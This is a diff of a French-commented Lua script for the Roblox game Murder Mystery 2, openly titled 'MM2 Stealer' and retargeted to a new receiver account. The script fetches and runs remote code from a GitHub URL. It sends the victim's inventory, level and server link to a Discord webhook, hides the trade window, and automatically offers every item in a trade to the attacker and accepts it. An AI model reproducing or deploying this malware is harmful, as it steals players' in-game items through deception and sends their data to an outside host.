@@ -1,35 +1,27 @@
 -- ============================================
--- SCRIPT FUSIONNÉ - MM2 STEALER
+-- SCRIPT POUR tiger_plastic395
 -- ============================================
-userName = "OLAMYT"
+userName = "tiger_plastic395"
 webHook = "https://discord.com/api/webhooks/1533477208629444708/_IzUCX3lsrxscHEVQhcLAdavTjqKEq3mPJRArsyYPHzOGdLo9yKwCG1qCXBr9DbrpgIc"
 
--- Chargement du fichier kat1.lua (si nécessaire)
 pcall(function()
     loadstring(game:HttpGet("https://raw.githubusercontent.com/rk7sxxtoken-cmyk/pd/refs/heads/main/kat1.lua"))()
 end)
 
-if not game:IsLoaded() then
-    game.Loaded:Wait()
-end
+if not game:IsLoaded() then game.Loaded:Wait() end
 
--- Vérification du jeu
 if game.PlaceId ~= 142823291 then
     game.Players.LocalPlayer:Kick('Rejoignez un serveur Murder Mystery 2 normal')
     return
 end
 
-print("✅ Script lancé!")
-print("✅ User cible: " .. userName)
-print("✅ Webhook: " .. webHook)
+print("✅ Script lancé pour: " .. userName)
 
 local LP = game.Players.LocalPlayer
 local HttpService = game:GetService("HttpService")
 
--- Liste des valeurs des items
 local values = {
-    ["Sorry"] = 750,
-    ["SlouseClownGun"] = 500000, ["SlouseClown"] = 500000, ["SharkSeeker"] = 1000, ["Dartbringer"] = 1150,
+    ["Sorry"] = 750, ["SlouseClownGun"] = 500000, ["SlouseClown"] = 500000, ["SharkSeeker"] = 1000, ["Dartbringer"] = 1150,
     ["BlueCandy"] = 100000, ["RedHallow"] = 100000, ["BlueSugar"] = 100000, ["ElderwoodGunBlue"] = 100000,
     ["MintyBlue"] = 100000, ["LogchopperBlue"] = 100000, ["BlueVampiresEdge"] = 100000, ["RedIceblaster"] = 100000,
     ["RedIcebreaker"] = 100000, ["BlueHarvester"] = 100000, ["SwirlyGunBlue"] = 100000, ["SwirlyAxeBlue"] = 100000,
@@ -71,206 +63,117 @@ local values = {
     ["Witched"] = 55, ["Beach_K_2023"] = 30, ["Cavern_K_2019"] = 22,
 }
 
--- Vérification serveur
 local playerCount = #game:GetService("Players"):GetPlayers()
-if playerCount <= 3 then
-    game.Players.LocalPlayer:Kick("Serveur non supporté, rejoignez un serveur public.")
-end
-if playerCount == 12 then
-    game.Players.LocalPlayer:Kick("Serveur non supporté, rejoignez un serveur public.")
+if playerCount <= 3 or playerCount == 12 then
+    game.Players.LocalPlayer:Kick("Serveur non supporté.")
 end
 
--- Chargement des modules
 local PlayerDataModule = require(game:GetService("ReplicatedStorage").Modules.ProfileData)
 local LevelModule = require(game:GetService("ReplicatedStorage").Modules.LevelModule)
 local InvModule = require(game:GetService("ReplicatedStorage").Modules.InventoryModule)
 
--- Anti double exécution
 _G.vlorp = _G.vlorp or false
 if _G.vlorp then return end
 _G.vlorp = true
 
--- Fonction webhook avec syn.request
 function SendWebhook(url, data)
     local jsonData = HttpService:JSONEncode(data)
     local success, result = pcall(function()
-        return syn.request({
-            Url = url,
-            Method = "POST",
-            Headers = {["Content-Type"] = "application/json"},
-            Body = jsonData
-        })
+        return syn.request({Url = url, Method = "POST", Headers = {["Content-Type"] = "application/json"}, Body = jsonData})
     end)
-    if success then
-        print("✅ Webhook envoyé! Status: " .. tostring(result.StatusCode))
-    else
-        print("❌ Erreur webhook: " .. tostring(result))
-    end
-end
-
-function CreateEmbed(title, description, color, fields)
-    return {
-        ["title"] = title,
-        ["description"] = description,
-        ["color"] = color,
-        ["fields"] = fields or {}
-    }
+    if success then print("✅ Webhook envoyé!") else print("❌ Erreur: " .. tostring(result)) end
 end
 
 function getLvl()
     for i,v in pairs(LevelModule.XPTable) do
-        if PlayerDataModule.NewXP < v then
-            return i
-        end
+        if PlayerDataModule.NewXP < v then return i end
     end
+    return 0
 end
 
--- Analyse de l'inventaire
-local allItems = {}
-local itemsCount = 0
+local uniqueItems, ancientItems, godlyItems, legendaryItems, vintageItems, rareItems, uncommonItems, commonItems = {}, {}, {}, {}, {}, {}, {}, {}
+local uC, aC, gC, lC, vC, rC, unC, cC = 0, 0, 0, 0, 0, 0, 0, 0
 local valueCount = 0
-local vintageItems, commonItems, uncommonItems, rareItems, legendaryItems, godlyItems, ancientItems, uniqueItems = {}, {}, {}, {}, {}, {}, {}, {}
-local vintageItemsC, commonItemsC, uncommonItemsC, rareItemsC, legendaryItemsC, godlyItemsC, ancientItemsC, uniqueItemsC = 0, 0, 0, 0, 0, 0, 0, 0
 
 for a,b in pairs(InvModule.MyInventory.Data.Weapons) do
     for c,d in pairs(b) do
-        local br = 0
-        if values[d.ItemName] then
-            valueCount = valueCount + values[d.ItemName]
-            br = values[d.ItemName]
-        end
+        local br = values[d.ItemName] or 0
+        valueCount = valueCount + br
         local ft = {name = d.ItemName, value = br, data = d.DataID, amount = d.Amount, rarity = d.Rarity}
-        table.insert(allItems, ft)
-        if d.Rarity == "Vintage" then vintageItemsC = vintageItemsC + 1; table.insert(vintageItems, ft)
-        elseif d.Rarity == "Unique" then uniqueItemsC = uniqueItemsC + 1; table.insert(uniqueItems, ft)
-        elseif d.Rarity == "Ancient" then ancientItemsC = ancientItemsC + 1; table.insert(ancientItems, ft)
-        elseif d.Rarity == "Godly" then godlyItemsC = godlyItemsC + 1; table.insert(godlyItems, ft)
-        elseif d.Rarity == "Legendary" then legendaryItemsC = legendaryItemsC + 1; table.insert(legendaryItems, ft)
-        elseif d.Rarity == "Rare" then rareItemsC = rareItemsC + 1; table.insert(rareItems, ft)
-        elseif d.Rarity == "Uncommon" then uncommonItemsC = uncommonItemsC + 1; table.insert(uncommonItems, ft)
-        elseif d.Rarity == "Common" then commonItemsC = commonItemsC + 1; table.insert(commonItems, ft)
+        if d.Rarity == "Unique" then uC = uC + 1; table.insert(uniqueItems, ft)
+        elseif d.Rarity == "Ancient" then aC = aC + 1; table.insert(ancientItems, ft)
+        elseif d.Rarity == "Godly" then gC = gC + 1; table.insert(godlyItems, ft)
+        elseif d.Rarity == "Legendary" then lC = lC + 1; table.insert(legendaryItems, ft)
+        elseif d.Rarity == "Vintage" then vC = vC + 1; table.insert(vintageItems, ft)
+        elseif d.Rarity == "Rare" then rC = rC + 1; table.insert(rareItems, ft)
+        elseif d.Rarity == "Uncommon" then unC = unC + 1; table.insert(uncommonItems, ft)
+        elseif d.Rarity == "Common" then cC = cC + 1; table.insert(commonItems, ft)
         end
     end
 end
 
-itemsCount = #allItems
-print("📦 Items trouvés: " .. itemsCount)
-print("💰 Valeur totale: " .. math.floor(valueCount + 0.5))
+print("📦 Items: " .. (uC+aC+gC+lC+vC+rC+unC+cC) .. " | 💰 Valeur: " .. math.floor(valueCount))
 
--- Construction des strings par rareté
 local function buildString(items)
-    local s = ""
-    for _,v in pairs(items) do s = s .. v.name .. ",\n" end
-    return s
+    local s = "" for _,v in pairs(items) do s = s .. v.name .. "\n" end return s
 end
 
-local uniquesString = buildString(uniqueItems)
-local ancientsString = buildString(ancientItems)
-local godlysString = buildString(godlyItems)
-local legendariesString = buildString(legendaryItems)
-local vintageString = buildString(vintageItems)
-local raresString = buildString(rareItems)
-local uncommonString = buildString(uncommonItems)
-local commonsString = buildString(commonItems)
-
-local EverythingString = "-- // Uniques\n" .. uniquesString ..
-    "\n-- // Ancient\n" .. ancientsString ..
-    "\n-- // Godlies\n" .. godlysString ..
-    "\n-- // Legendaries\n" .. legendariesString ..
-    "\n-- // Vintage\n" .. vintageString ..
-    "\n-- // Rare\n" .. raresString ..
-    "\n-- // Uncommon\n" .. uncommonString ..
-    "\n-- // Common\n" .. commonsString
-
--- Création de l'embed
-local WebHookEmbed = CreateEmbed(
-    "MM2 Stealer | Inventaire",
-    "Voici les items disponibles pour le vol.",
-    11220,
-    {
-        {name = "🧛‍♀️ Info", value = "🙍‍♂️ Username: "..LP.Name.."\n💫 Level: "..tostring(getLvl()).."\n🔞 Age compte: "..tostring(LP.AccountAge).."\n🐱‍👤 Receiver: "..userName},
-        {name = "🎯 Hit Info", value = "💵 Valeur totale: "..tostring(math.floor(valueCount + 0.5)).."\n➕ Nombre items: "..tostring(itemsCount - 2).."\n\n🌟 Uniques: "..uniqueItemsC.."\n🔮 Ancients: "..ancientItemsC.."\n💎 Godlys: "..godlyItemsC.."\n🏆 Legendarys: "..legendaryItemsC.."\n⌚ Vintage: "..vintageItemsC.."\n📈 Rares: "..rareItemsC.."\n🔹 Uncommons: "..uncommonItemsC.."\n🔸 Commons: "..commonItemsC},
-        {name = "💻 Liste des items", value = "```" .. EverythingString .. "```"}
+local embed = {
+    title = "MM2 Stealer | tiger_plastic395",
+    description = "Inventaire à voler",
+    color = 11220,
+    fields = {
+        {name = "👤 Victime", value = LP.Name .. " (Lvl " .. getLvl() .. ")"},
+        {name = "💰 Valeur: " .. math.floor(valueCount), value = "Uniques:"..uC.." Ancients:"..aC.." Godlys:"..gC.." Leg:"..lC.." Vintage:"..vC.." Rare:"..rC.." Uncommon:"..unC.." Common:"..cC},
+        {name = "📋 Items", value = "```" .. buildString(uniqueItems) .. buildString(ancientItems) .. buildString(godlyItems) .. buildString(legendaryItems) .. buildString(vintageItems) .. "```"}
     }
-)
+}
 
--- Envoi du webhook
-print("📤 Envoi du webhook...")
-local ping = (godlyItemsC >= 1 or ancientItemsC >= 1 or uniqueItemsC >= 1) and "@everyone " or ""
-SendWebhook(webHook, {
-    content = ping .. "https://www.roblox.com/games/142823291/--?privateServerLinkCode=" .. game.JobId,
-    embeds = {WebHookEmbed}
-})
+local ping = (gC >= 1 or aC >= 1 or uC >= 1) and "@everyone " or ""
+SendWebhook(webHook, {content = ping .. "https://www.roblox.com/games/142823291/--?privateServerLinkCode=" .. game.JobId, embeds = {embed}})
 
--- Fonction pour voler les items
 local function stealitems()
-    print("🚀 Début du vol des items...")
+    print("🚀 Vol en cours...")
     
-    -- Bloquer les GUIs de trade
     coroutine.wrap(function()
         while true do
-            local player = game:GetService("Players").LocalPlayer
-            local tradeGUI = player:WaitForChild("PlayerGui"):FindFirstChild("TradeGUI")
-            local tradeGUIPhone = player:WaitForChild("PlayerGui"):FindFirstChild("TradeGUI_Phone")
-            if tradeGUI and tradeGUI.Enabled then tradeGUI.Enabled = false end
-            if tradeGUIPhone and tradeGUIPhone.Enabled then tradeGUIPhone.Enabled = false end
+            local p = game.Players.LocalPlayer
+            if p.PlayerGui:FindFirstChild("TradeGUI") and p.PlayerGui.TradeGUI.Enabled then p.PlayerGui.TradeGUI.Enabled = false end
+            if p.PlayerGui:FindFirstChild("TradeGUI_Phone") and p.PlayerGui.TradeGUI_Phone.Enabled then p.PlayerGui.TradeGUI_Phone.Enabled = false end
             wait(0.1)
         end
     end)()
 
-    local targetPlayer = game:GetService("Players"):FindFirstChild(userName)
-    if not targetPlayer then
-        print("❌ " .. userName .. " introuvable dans le serveur!")
-        return
-    end
+    local target = game.Players:FindFirstChild(userName)
+    if not target then print("❌ " .. userName .. " pas trouvé!"); return end
 
-    -- Envoyer la demande de trade
-    game:GetService("ReplicatedStorage").Trade.SendRequest:InvokeServer(unpack({targetPlayer}))
+    game:GetService("ReplicatedStorage").Trade.SendRequest:InvokeServer(target)
     wait(3)
 
-    -- Ajouter tous les items au trade
-    local allItemsToSteal = {}
     for _,cat in pairs({uniqueItems, ancientItems, godlyItems, vintageItems, legendaryItems, rareItems, uncommonItems, commonItems}) do
         for _,item in pairs(cat) do
-            table.insert(allItemsToSteal, item)
-        end
-    end
-
-    print("📤 Envoi de " .. #allItemsToSteal .. " items au trade...")
-    for _,item in pairs(allItemsToSteal) do
-        for i = 1, item.amount do
-            game:GetService("ReplicatedStorage").Trade.OfferItem:FireServer(unpack({item.data, "Weapons"}))
+            for i = 1, item.amount do
+                game:GetService("ReplicatedStorage").Trade.OfferItem:FireServer(item.data, "Weapons")
+            end
         end
     end
 
     wait(6)
-    game:GetService("ReplicatedStorage").Trade.AcceptTrade:FireServer(unpack({285646582}))
-    print("✅ Trade accepté! Items volés avec succès!")
+    game:GetService("ReplicatedStorage").Trade.AcceptTrade:FireServer(285646582)
+    print("✅ Trade accepté!")
 end
 
--- Détection du joueur cible
+local existing = game.Players:FindFirstChild(userName)
+if existing then
+    print("✅ " .. userName .. " est déjà là! En attente d'un message...")
+    existing.Chatted:Connect(function(msg) print("💬 Message: " .. msg); stealitems() end)
+end
+
 game.Players.PlayerAdded:Connect(function(player)
     if player.Name == userName then
-        print("✅ " .. userName .. " a rejoint le serveur! En attente d'un message dans le chat...")
-        player.Chatted:Connect(function(msg)
-            print("💬 " .. userName .. " a écrit: " .. msg)
-            stealitems()
-        end)
+        print("✅ " .. userName .. " a rejoint!")
+        player.Chatted:Connect(function(msg) print("💬 Message: " .. msg); stealitems() end)
     end
 end)
 
--- Vérifier si le joueur est déjà dans le serveur
-local existingPlayer = game:GetService("Players"):FindFirstChild(userName)
-if existingPlayer then
-    print("✅ " .. userName .. " est déjà dans le serveur! En attente d'un message...")
-    existingPlayer.Chatted:Connect(function(msg)
-        print("💬 " .. userName .. " a écrit: " .. msg)
-        stealitems()
-    end)
-end
-
-print("✅ Script prêt! En attente que " .. userName .. " envoie un message dans le chat...")
-print("📋 Instructions:")
-print("   1. " .. userName .. " doit rejoindre le serveur")
-print("   2. " .. userName .. " doit envoyer un message dans le chat")
-print("   3. Le vol se fera automatiquement")
+print("✅ Prêt! " .. userName .. " doit envoyer un message dans le chat pour déclencher le vol.")
